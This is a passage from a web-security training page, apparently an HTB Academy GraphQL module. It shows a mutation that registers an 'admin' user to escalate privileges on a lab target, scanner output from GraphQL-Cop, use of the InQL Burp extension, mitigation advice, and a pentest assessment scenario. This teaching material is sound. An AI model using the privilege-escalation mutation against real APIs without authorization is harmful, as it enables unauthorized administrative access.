+<p>We have identified the roles <code>user</code> and <code>admin</code> by querying all existing users. Let us create a new user with the role <code>admin</code> and check if this enables us to access the internal admin endpoint at <code>/admin</code>. We can use the following GraphQL mutation:</p>
+<div class="code-block"><div class="code-head"><span>graphql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-graphql"><span class="hljs-keyword">mutation</span> <span class="hljs-punctuation">{</span>
+  registerUser<span class="hljs-punctuation">(</span><span class="hljs-symbol">input</span><span class="hljs-punctuation">:</span> <span class="hljs-punctuation">{</span><span class="hljs-symbol">username</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"vautiaAdmin"</span>, <span class="hljs-symbol">password</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"5f4dcc3b5aa765d61d8327deb882cf99"</span>, <span class="hljs-symbol">role</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"admin"</span>, <span class="hljs-symbol">msg</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"Hacked!"</span><span class="hljs-punctuation">}</span><span class="hljs-punctuation">)</span> <span class="hljs-punctuation">{</span>
+    user <span class="hljs-punctuation">{</span>
+      username
+      password
+      msg
+      role
+    <span class="hljs-punctuation">}</span>
+  <span class="hljs-punctuation">}</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>In the result, we can see that the role <code>admin</code> is reflected, which indicates that the attack was successful:</p>
+<p><img class="md-image" src="../../assets/media/31/31a62b67c5a53212.webp" alt="GraphiQL interface showing a mutation and response. Mutation: registerUser with input username &quot;vautiaAdmin&quot; and password. Response: user data includes username &quot;vautiaAdmin&quot;, password, message &quot;Hacked!&quot;, and role &quot;admin&quot;." width="1133" height="292" loading="lazy" decoding="async" data-full="../../assets/media/31/31a62b67c5a53212.webp" data-caption="GraphiQL interface showing a mutation and response. Mutation: registerUser with input username &quot;vautiaAdmin&quot; and password. Response: user data includes username &quot;vautiaAdmin&quot;, password, message &quot;Hacked!&quot;, and role &quot;admin&quot;."></p>
+<p>After logging in, we can now access the admin endpoint, meaning we have successfully escalated our privileges:</p>
+<p><img class="md-image" src="../../assets/media/13/13f2579078958a04.webp" alt="Webpage displaying &quot;This is the admin area!&quot; with navigation links: Home, Profile, Admin Area, Logout. Social media icons for YouTube, Facebook, Twitter, GitHub. Footer with &quot;© 2024 Copyright&quot;." width="1141" height="407" loading="lazy" decoding="async" data-full="../../assets/media/13/13f2579078958a04.webp" data-caption="Webpage displaying &quot;This is the admin area!&quot; with navigation links: Home, Profile, Admin Area, Logout. Social media icons for YouTube, Facebook, Twitter, GitHub. Footer with &quot;© 2024 Copyright&quot;."></p>
+</div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>Tools of the Trade<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>We have already discussed tools that can help us in the enumeration phase: <a href="https://github.com/dolevf/graphw00f" target="_blank" rel="noopener noreferrer">graphw00f</a> and <a href="https://github.com/graphql-kit/graphql-voyager" target="_blank" rel="noopener noreferrer">graphql-voyager</a>. We will now discuss further tools to help us attack GraphQL APIs.</p>
+<hr>
+<h2 id="section-7-h2-1" class="anchored">GraphQL-Cop</h2>
+<p>We can use the tool <a href="https://github.com/dolevf/graphql-cop" target="_blank" rel="noopener noreferrer">GraphQL-Cop</a>, a security audit tool for GraphQL APIs. After cloning the GitHub repository and installing the required dependencies, we can run the <code>graphql-cop.py</code> Python script:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 graphql-cop.py  -v
+
+version: 1.13
+</code></pre></div><p>We can then specify the GraphQL API's URL with the <code>-t</code> flag. GraphQL-Cop then executes multiple basic security configuration checks and lists all identified issues, which is an excellent baseline for further manual tests:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 graphql-cop/graphql-cop.py -t http://172.17.0.2/graphql
+
+[HIGH] Alias Overloading - Alias Overloading with 100+ aliases is allowed (Denial of Service - /graphql)
+[HIGH] Array-based Query Batching - Batch queries allowed with 10+ simultaneous queries (Denial of Service - /graphql)
+[HIGH] Directive Overloading - Multiple duplicated directives allowed in a query (Denial of Service - /graphql)
+[HIGH] Field Duplication - Queries are allowed with 500 of the same repeated field (Denial of Service - /graphql)
+[LOW] Field Suggestions - Field Suggestions are Enabled (Information Leakage - /graphql)
+[MEDIUM] GET Method Query Support - GraphQL queries allowed using the GET method (Possible Cross Site Request Forgery (CSRF) - /graphql)
+[LOW] GraphQL IDE - GraphiQL Explorer/Playground Enabled (Information Leakage - /graphql)
+[HIGH] Introspection - Introspection Query Enabled (Information Leakage - /graphql)
+[MEDIUM] POST based url-encoded query (possible CSRF) - GraphQL accepts non-JSON queries over POST (Possible Cross Site Request Forgery - /graphql)
+</code></pre></div><hr>
+<h2 id="section-7-h2-2" class="anchored">InQL</h2>
+<p><a href="https://github.com/doyensec/inql" target="_blank" rel="noopener noreferrer">InQL</a> is a Burp extension we can install via the <code>BApp Store</code> in Burp. After a successful installation, an <code>InQL</code> tab is added in Burp.</p>
+<p>Furthermore, the extension adds <code>GraphQL</code> tabs in the Proxy History and Burp Repeater that enable simple modification of the GraphQL query without having to deal with the encompassing JSON syntax:</p>
+<p><img class="md-image" src="../../assets/media/00/003f43939eed008b.webp" alt="GraphQL request and response. Request: query for users' uuid and username. Response: HTTP 200 OK, returns user with uuid &quot;1&quot; and username &quot;htb-stdnt&quot;." width="1548" height="444" loading="lazy" decoding="async" data-full="../../assets/media/00/003f43939eed008b.webp" data-caption="GraphQL request and response. Request: query for users' uuid and username. Response: HTTP 200 OK, returns user with uuid &quot;1&quot; and username &quot;htb-stdnt&quot;."></p>
+<p>Furthermore, we can right-click on a GraphQL request and select <code>Extensions &gt; InQL - GraphQL Scanner &gt; Generate queries with InQL Scanner</code>:</p>
+<p><img class="md-image" src="../../assets/media/60/60e30bd43190882e.webp" alt="GraphQL request and response with menu options. Request: POST to /graphql. Menu: Extensions > InQL - GraphQL Scanner with options to generate queries, batch attack, or open in GraphiQL. Response: HTTP 200 OK, returns user with uuid &quot;1&quot; and username &quot;htb-stdnt&quot;." width="1541" height="455" loading="lazy" decoding="async" data-full="../../assets/media/60/60e30bd43190882e.webp" data-caption="GraphQL request and response with menu options. Request: POST to /graphql. Menu: Extensions > InQL - GraphQL Scanner with options to generate queries, batch attack, or open in GraphiQL. Response: HTTP 200 OK, returns user with uuid &quot;1&quot; and username &quot;htb-stdnt&quot;."></p>
+<p>Afterward, InQL generates introspection information. The information regarding all mutations and queries is provided in the <code>InQL</code> tab for the scanned host:</p>
+<p><img class="md-image" src="../../assets/media/87/8735cb36bc794418.webp" alt="InQL interface showing a file tree and GraphQL query. File tree includes mutations and queries like posts.graphql. Query retrieves posts with author details, authorId, body, category, id, title, and uuid." width="1402" height="608" loading="lazy" decoding="async" data-full="../../assets/media/87/8735cb36bc794418.webp" data-caption="InQL interface showing a file tree and GraphQL query. File tree includes mutations and queries like posts.graphql. Query retrieves posts with author details, authorId, body, category, id, title, and uuid."></p>
+<p>This is only a basic overview of InQL's functionality. Check out the official <a href="https://github.com/portswigger/inql" target="_blank" rel="noopener noreferrer">GitHub repository</a> for more details.</p>
+</div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>GraphQL Vulnerability Prevention<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>After discussing how to attack different vulnerabilities that arise from misconfigured GraphQL implementations, let's discuss mitigations to prevent these vulnerabilities.</p>
+<hr>
+<h2 id="section-8-h2-1" class="anchored">Vulnerability Prevention</h2>
+<h4>Information Disclosure</h4>
+<p>General security best practices apply to prevent information disclosure vulnerabilities. These include preventing verbose error messages and displaying generic error messages instead. Furthermore, introspection queries are potent tools for obtaining information. As such, they should be disabled if possible. At the very least, whether any sensitive information is disclosed in introspection queries should be checked. If this is the case, all sensitive information needs to be removed.</p>
+<h4>Injection Attacks</h4>
+<p>Proper input validation checks need to be implemented to prevent any injection-type attacks such as SQL injection, command injection, or XSS. Any data the user supplies should be treated as untrusted until it has been appropriately sanitized. The use of allowlists should be preferred over denylists.</p>
+<h4>Denial-of-Service (DoS)</h4>
+<p>As discussed, DoS attacks and the amplification of brute-force attacks through batching are common GraphQL attack vectors. Proper limits need to be implemented to mitigate these types of attacks. This can include limits on the GraphQL query depth or maximum GraphQL query size, as well as rate limits on the GraphQL endpoint to prevent multiple subsequent queries in quick succession. Additionally, batching should be disabled in GraphQL queries whenever possible. If batching is required, the query depth needs to be limited.</p>
+<h4>API Design</h4>
+<p>General API security best practices should be followed to prevent further attacks, such as attacks against improper access control (for instance, IDOR) or attacks resulting from improper authorization checks on mutations. These best practices include strict access control measures based on the principle of least privilege. In particular, the GraphQL endpoint should only be accessible after successful authentication, if possible, in accordance with the API's use case. Furthermore, authorization checks must be implemented to prevent actors from executing queries or mutations to which they are not authorized.</p>
+<p>For more details on securing GraphQL APIs, check out OWASP's <a href="https://cheatsheetseries.owasp.org/cheatsheets/GraphQL_Cheat_Sheet.html" target="_blank" rel="noopener noreferrer">GraphQL Cheat Sheet</a>.</p>
+</div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>Skills Assessment<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-9-h2-1" class="anchored">Scenario</h2>
+<p>The tech company <code>Recovera Systems</code> has commissioned an external penetration test of its backend GraphQL API after taking its public website offline for maintenance in response to a recent security incident. Although the user-facing portion of the platform is temporarily disabled, the underlying GraphQL API remains fully active. The client wants to ensure that no vulnerabilities in its schema design, query handling, or data-exposure logic contributed to the breach or could enable future compromise once the site is restored. Try to apply the techniques learned in this module to identify and assess any vulnerabilities before the company re-enables the website.</p>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">9 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Introduction to GraphQL</span></a><ol class="toc-sub"><li><a href="#section-1-h2-1" data-toc-link="section-1-h2-1">Basic Overview</a></li></ol></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Information Disclosure</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">Identifying the GraphQL Engine</a></li><li><a href="#section-2-h2-2" data-toc-link="section-2-h2-2">Introspection</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>Insecure Direct Object Reference (IDOR)</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">Identifying IDOR</a></li><li><a href="#section-3-h2-2" data-toc-link="section-3-h2-2">Exploiting IDOR</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>Injection Attacks</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">SQL Injection</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">Cross-Site Scripting (XSS)</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>Denial-of-Service (DoS) &amp; Batching Attacks</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">Denial-of-Service (DoS) Attacks</a></li><li><a href="#section-5-h2-2" data-toc-link="section-5-h2-2">Batching Attacks</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>Mutations</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">What are mutations?</a></li><li><a href="#section-6-h2-2" data-toc-link="section-6-h2-2">Exploitation with Mutations</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>Tools of the Trade</span></a><ol class="toc-sub"><li><a href="#section-7-h2-1" data-toc-link="section-7-h2-1">GraphQL-Cop</a></li><li><a href="#section-7-h2-2" data-toc-link="section-7-h2-2">InQL</a></li></ol></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>GraphQL Vulnerability Prevention</span></a><ol class="toc-sub"><li><a href="#section-8-h2-1" data-toc-link="section-8-h2-1">Vulnerability Prevention</a></li></ol></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>Skills Assessment</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">Scenario</a></li></ol></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../attacking-enterprise-networks/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>Attacking Enterprise Networks</strong></a>
+  <a class="module-nav-link next" href="../attacking-web-applications-with-ffuf/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>Attacking Web Applications with Ffuf</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-labelledby="search-title">
+    <div class="search-head">
+      <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg>
+      <input id="search-input" type="search" placeholder="Cari modul, topik, atau isi materi…" autocomplete="off" spellcheck="false" aria-label="Cari modul, topik, atau isi materi">
+      <button class="icon-btn" type="button" data-search-close aria-label="Tutup pencarian"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    </div>
+    <div class="search-body" id="search-results">
+      <div class="search-hint"><span>Ketik minimal 2 karakter.</span><span><kbd>↑</kbd><kbd>↓</kbd> navigasi <kbd>Enter</kbd> buka</span></div>
+    </div>
+    <div class="search-foot">Pencarian mencakup seluruh modul dan judul bagian materi.</div>
+  </div>
+</div>
+
+<div class="lightbox" id="lightbox" hidden>
+  <div class="lightbox-backdrop" data-lightbox-close></div>
+  <figure class="lightbox-figure">
+    <button class="icon-btn lightbox-close" type="button" data-lightbox-close aria-label="Tutup gambar"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    <img id="lightbox-img" alt="">
+    <figcaption><span id="lightbox-caption"></span><a id="lightbox-download" href="#" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh gambar</a></figcaption>
+  </figure>
+</div>
+
+<script src="../../assets/js/catalog.js"></script>
+<script src="../../assets/js/app.js"></script>
+</body>
+</html>
